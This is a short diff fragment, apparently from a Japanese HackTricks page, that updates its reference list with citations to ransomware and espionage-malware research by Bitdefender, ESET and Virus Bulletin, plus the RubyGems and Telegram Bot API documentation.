-- [15] [Bitdefender – 3AM、ヨーロッパの学校を襲う](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [14] [RubyGems.org API – gemおよびWebhookのメソッド](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 欧州の学校を襲う3AM](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin - Gorbag：国境のオーク（ホワイトペーパー）](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag：ウクライナで情報を収集する国境のオーク](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot API - ドキュメントを送信](https://core.telegram.org/bots/api#senddocument)
